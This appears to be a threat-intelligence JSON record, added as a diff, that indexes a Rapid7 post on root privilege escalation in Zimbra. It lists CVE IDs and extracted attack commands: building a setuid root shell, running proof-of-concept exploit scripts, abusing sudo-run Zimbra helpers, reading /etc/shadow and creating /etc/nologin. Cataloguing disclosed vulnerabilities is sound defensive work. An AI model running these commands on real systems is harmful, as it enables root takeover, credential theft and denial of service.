@@ -1,0 +1,106 @@
+{
+ "id": "2026-12-17-rapid7-four-roads-to-root-local-privilege-escalation-in-zimbra-part",
+ "source": "rapid7",
+ "sourceName": "Rapid7",
+ "title": "Four Roads to Root: Local Privilege Escalation in Zimbra (Part 4)",
+ "url": "https://www.rapid7.com/blog/post/ve-zimbra-privilege-escalation-and-email-to-root-part-4",
+ "published": "2026-12-17",
+ "summary": "OverviewRapid7 reported more than 80 vulnerabilities during its assessment of Zimbra Collaboration Suite (ZCS). Part 1 covered account compromise, email impersonation and unauthorized mailbox access, while Part 2 followed malicious email into the signed-in web client. Part 3 examined Zimbra's document services and reached command execution as the Unix account zimbra. This final post continues from that account to root through four local privilege-escalation flaws.Zimbra runs its mail application and supporting services as zimbra, reserving root for selected maintenance tasks. That separation s",
+ "techniques": [],
+ "cves": [
+  "CVE-2026-50057",
+  "CVE-2026-50056",
+  "CVE-2026-93645",
+  "CVE-2026-93640",
+  "CVE-2026-93647",
+  "CVE-2026-93643",
+  "CVE-2026-73571"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cp /bin/bash /tmp/rootbash",
+   "program": "cp",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chown root:root /tmp/rootbash",
+   "program": "chown",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod 4755 /tmp/rootbash",
+   "program": "chmod",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "python3 pocs/CVE-2026-50057/postfix_sudo_lpe.py --exploit",
+   "program": "python3",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod 700 /tmp/pwn.sh",
+   "program": "chmod",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo /opt/zimbra/libexec/zmmailboxdmgr start \\",
+   "program": "sudo",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "python3 pocs/CVE-2026-50056/zmmailboxdmgr_jvm_lpe.py --exploit",
+   "program": "python3",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sh restore.sh || exit 90 # [10] restore the original monitor PID as root",
+   "program": "sh",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "python3 pocs/CVE-2026-93645/zmstat_fd_root.py --command id",
+   "program": "python3",
+   "section": "Exploitation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo /opt/zimbra/libexec/zmunbound -c /tmp/read.conf 2>&1 # [2] select the attacker's configuration",
+   "program": "sudo",
+   "section": "Reading /etc/shadow"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "python3 pocs/CVE-2026-93640/zmunbound_file_access.py --read /etc/shadow --output recovered-shadow --raw-errors",
+   "program": "python3",
+   "section": "Reading /etc/shadow"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "python3 pocs/CVE-2026-93640/zmunbound_file_access.py --append /etc/nologin",
+   "program": "python3",
+   "section": "Creating /etc/nologin"
+  }
+ ]
+}
